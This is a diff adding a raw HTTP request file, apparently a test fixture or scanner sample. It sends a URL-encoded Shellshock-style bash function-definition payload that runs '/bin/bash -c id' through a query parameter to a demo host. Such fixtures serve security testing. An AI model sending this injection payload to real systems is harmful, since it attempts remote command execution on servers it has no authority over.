@@ -1,0 +1,4 @@
+GET /a?input=()%0a{%0a:;%0a};%0a/bin/bash%0a-c%0aid HTTP/1.1
+Host: demo.example.com
+Connection: close
+
